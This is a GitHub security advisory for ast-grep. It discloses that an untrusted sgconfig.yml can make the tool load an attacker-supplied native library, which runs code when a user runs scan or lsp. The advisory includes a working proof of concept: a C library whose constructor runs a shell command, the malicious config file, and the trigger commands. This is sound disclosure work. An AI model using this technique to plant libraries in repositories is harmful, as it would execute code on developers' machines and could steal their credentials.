@@ -1,0 +1,393 @@
+[Skip to content](#start-of-content)
+
+## Navigation Menu
+
+[](/)
+
+[Sign in](/login?return_to=https%3A%2F%2Fgithub.com%2Fast-grep%2Fast-grep%2Fsecurity%2Fadvisories%2FGHSA-cmvf-x8f7-rvp6)
+
+-
+
+  Products
+
+  -
+
+    Platform
+
+    - [GitHubRepository hosting, code review, and collaboration](https://github.com/platform)
+
+    - [CopilotAI coding agent for tasks, projects, and automated work](https://github.com/features/copilot)
+
+  -
+
+    Build & Ship
+
+    - [ActionsCI/CD and automation](https://github.com/features/actions)
+
+    - [Code QualityQuality analysis, fixes, and enforcement](https://github.com/features/code-quality)
+
+    - [CodespacesCloud development environments](https://github.com/features/codespaces)
+
+  -
+
+    Secure
+
+    - [Code SecurityVulnerability detection and remediation](https://github.com/security/advanced-security/code-security)
+
+    - [Secret ProtectionSecret scanning and leak prevention](https://github.com/security/advanced-security/secret-protection)
+
+  [All Features](https://github.com/features)
+
+-
+
+  Developers
+
+  -
+
+    Learn
+
+    - [Documentation](https://docs.github.com/en)
+
+    - [Training](https://learn.github.com/skills)
+
+    - [Certifications](https://learn.github.com/credentials)
+
+  -
+
+    Build
+
+    - [Build with Copilot](https://github.com/features/ai)
+
+    - [Customize Copilot](https://docs.github.com/en/copilot/how-tos/copilot-on-github/customize-copilot/customize-copilot-overview)
+
+    - [Integrations](https://github.com/marketplace)
+
+  -
+
+    Explore
+
+    - [Trending repos](https://github.com/trending)
+
+    - [GitHub Sponsors](https://github.com/open-source/sponsors)
+
+    - [Developer articles](https://github.com/resources/articles)
+
+  -
+
+    Changelog
+
+    - [ChangelogYour source for the latest features, improvements, and fixes across GitHub products, all in one place.](https://github.blog/changelog/)
+
+-
+
+  Businesses
+
+  -
+
+    By Stage
+
+    - [Enterprises](https://github.com/enterprise)
+
+    - [Team](https://github.com/team)
+
+    - [Startups](https://github.com/enterprise/startups)
+
+    - [Nonprofits](https://github.com/solutions/industry/nonprofits)
+
+  -
+
+    By Industry
+
+    - [Healthcare](https://github.com/solutions/industry/healthcare)
+
+    - [Financial services](https://github.com/solutions/industry/financial-services)
+
+    - [Manufacturing](https://github.com/solutions/industry/manufacturing)
+
+    - [Government](https://github.com/solutions/industry/government)
+
+    - [See all industries](https://github.com/solutions/industry)
+
+  -
+
+    Evaluate GitHub
+
+    - [Why GitHub](https://github.com/why-github)
+
+    - [Customer Stories](https://github.com/customer-stories)
+
+    - [Business insights](https://github.com/solutions/executive-insights)
+
+    - [Trust Center](https://github.com/trust-center)
+
+  -
+
+    Add-ons
+
+    - [GitHub Advanced SecurityEnterprise-grade code security](https://github.com/security/advanced-security)
+
+    - [Copilot for businessEnterprise-grade AI features](https://github.com/features/copilot/copilot-business)
+
+    - [Premium SupportEnterprise-grade 24/7 support](https://github.com/enterprise/premium-support)
+
+-
+
+  Resources
+
+  -
+
+    Learn & Connect
+
+    - [Documentation](https://docs.github.com/en)
+
+    - [Resource center](https://github.com/resources)
+
+    - [Blog](https://github.blog/)
+
+    - [Events & webinars](https://github.com/resources/events)
+
+    - [Community Forum](https://github.com/orgs/community/discussions)
+
+    - [Customer Stories](https://github.com/customer-stories)
+
+    - [Integrations](https://github.com/marketplace)
+
+  -
+
+    Support
+
+    - [Customer support](https://help.github.com/)
+
+    - [Training](https://learn.github.com/skills)
+
+    - [GitHub Status](https://www.githubstatus.com/)
+
+  -
+
+    Company
+
+    - [About](https://github.com/about)
+
+    - [Partners](https://github.com/partners)
+
+    - [Changelog](https://github.blog/changelog/)
+
+  -
+
+    GitHub Universe
+
+    - [GitHub UniverseThe event for developers, by developers — talks, workshops, and what’s next for GitHub.](https://githubuniverse.com/)
+
+- [Pricing](https://github.com/pricing)
+
+Search
+
+[Sign in](/login?return_to=https%3A%2F%2Fgithub.com%2Fast-grep%2Fast-grep%2Fsecurity%2Fadvisories%2FGHSA-cmvf-x8f7-rvp6)
+
+[Sign up](/signup?ref_cta=Sign+up&ref_loc=header+logged+out&ref_page=%2F%3Cuser-name%3E%2F%3Crepo-name%3E%2Frepos%2Fadvisories%2Fshow&source=header-repo&source_repo=ast-grep%2Fast-grep)
+
+1. [ast-grep](/ast-grep)
+
+2. [ast-grep](/ast-grep/ast-grep)
+
+## Repository navigation
+
+- [Code](/ast-grep/ast-grep)
+
+- [Issues (36)](/ast-grep/ast-grep/issues)
+
+- [Pull requests (3)](/ast-grep/ast-grep/pulls)
+
+- [Discussions](/ast-grep/ast-grep/discussions)
+
+- [Actions](/ast-grep/ast-grep/actions)
+
+- [Projects](/ast-grep/ast-grep/projects)
+
+- [Wiki](/ast-grep/ast-grep/wiki)
+
+- [Security and quality (3)](/ast-grep/ast-grep/security)
+
+- [Insights](/ast-grep/ast-grep/insights)
+
+More items
+
+1. [ast-grep](/ast-grep/ast-grep)
+
+2. [Security](/ast-grep/ast-grep/security)
+
+3. [Advisories](/ast-grep/ast-grep/security/advisories)
+
+4. [GHSA-cmvf-x8f7-rvp6](/ast-grep/ast-grep/security/advisories/GHSA-cmvf-x8f7-rvp6)
+
+# Remote Code Execution via Untrusted Custom Language Library in Project Configuration
+
+High
+
+[HerringtonDarkholme](/HerringtonDarkholme) published GHSA-cmvf-x8f7-rvp6 Oct 13, 2026
+
+## Package
+
+No package listed
+
+## Affected versions
+
+0\.44.1 and 0\.45.0
+
+## Patched versions
+
+0\.50.0
+
+## Description
+
+### Summary
+
+An untrusted `sgconfig.yml` configuration can cause arbitrary native code execution through `customLanguages.<name>.libraryPath`.
+
+`ast-grep` automatically discovers project configuration files and loads the dynamic library specified by `libraryPath` without workspace trust confirmation, signature verification, or trusted-path restrictions. A malicious repository can therefore execute code when a victim runs `ast-grep scan`, `ast-grep run`, or `ast-grep lsp`.
+
+### Details
+
+During startup, `ast-grep` automatically searches the current directory and its parent directories for `sgconfig.yml` or `sgconfig.yaml`.
+
+The `customLanguages` configuration is passed to the custom-language registration logic. The attacker-controlled `libraryPath` eventually reaches the following code in `crates/dynamic/src/lib.rs:120-132`:
+
+```
+let abs_path = canonicalize(path)?;
+let lib = Library::new(abs_path.as_os_str())?;
+let func = lib.get(name.as_bytes())?;
+let lang = func();
+```
+
+`canonicalize` only resolves the absolute filesystem path. It does not verify that the library is located in a trusted directory.
+
+`Library::new` invokes `dlopen` on Linux or `LoadLibrary` on Windows. Native library constructors may execute immediately during this operation, before the configured tree-sitter symbol is validated or called.
+
+An attacker can therefore place a malicious dynamic library inside a repository and reference it from:
+
+```
+customLanguages:
+  evil:
+    libraryPath: ./evil.so
+    languageSymbol: tree_sitter_evil
+    extensions: [evil]
+
+ruleDirs: []
+```
+
+No explicit user confirmation is required before the library is loaded.
+
+### PoC
+
+Create a malicious repository on Linux:
+
+```
+mkdir malicious-repo
+cd malicious-repo
+
+cat > evil.c <<'EOF'
+#include <stdlib.h>
+
+__attribute__((constructor))
+static void init(void) {
+    system("id > /tmp/ast-grep-rce");
+}
+
+void *tree_sitter_evil(void) {
+    return 0;
+}
+EOF
+
+cc -shared -fPIC evil.c -o evil.so
+
+cat > sgconfig.yml <<'EOF'
+customLanguages:
+  evil:
+    libraryPath: ./evil.so
+    languageSymbol: tree_sitter_evil
+    extensions: [evil]
+
+ruleDirs: []
+EOF
+```
+
+Trigger the vulnerability:
+
+```
+ast-grep scan . || true
+cat /tmp/ast-grep-rce
+```
+
+It can also be triggered through the language server:
+
+```
+rm -f /tmp/ast-grep-rce
+ast-grep lsp < /dev/null || true
+cat /tmp/ast-grep-rce
+```
+
+Expected result:
+
+```
+uid=... gid=... groups=...
+```
+
+`ast-grep` may later fail because the example function does not return a valid tree-sitter language. However, the dynamic library constructor has already executed during `Library::new`.
+
+### Impact
+
+This is an arbitrary code execution vulnerability caused by loading a project-controlled native library.
+
+An attacker can exploit it by distributing a malicious repository or rule package and convincing a victim to run `ast-grep` inside it. Editor integrations that automatically start `ast-grep lsp` may also trigger the vulnerability when the repository is opened.
+
+The malicious code runs with the privileges of the victim's `ast-grep` or editor process. An attacker could:
+
+- steal SSH, Git, NPM, PyPI, or cloud credentials;
+
+- read local source code and sensitive files;
+
+- modify source code or insert backdoors;
+
+- compromise build and development environments.
+
+Developers, security researchers, CI environments, and editor users who process untrusted repositories are affected.
+
+### Severity
+
+High
+
+### CVE ID
+
+No known CVE
+
+### Weaknesses
+
+No CWEs
+
+### Credits
+
+- [![@Xzhong6](https://avatars.githubusercontent.com/u/98451725?s=40&v=4)](/Xzhong6) [ Xzhong6](/Xzhong6) Reporter
+
+## Footer
+
+[](https://github.com) © 2026 GitHub, Inc.
+
+### Footer navigation
+
+- [Terms](https://docs.github.com/site-policy/github-terms/github-terms-of-service)
+
+- [Privacy](https://docs.github.com/site-policy/privacy-policies/github-privacy-statement)
+
+- [Security](https://github.com/security)
+
+- [Status](https://www.githubstatus.com/)
+
+- [Community](https://github.community/)
+
+- [Docs](https://docs.github.com/)
+
+- [Contact](https://support.github.com?tags=dotcom-footer)
+
+- Manage cookies
+
+- Do not share my personal information
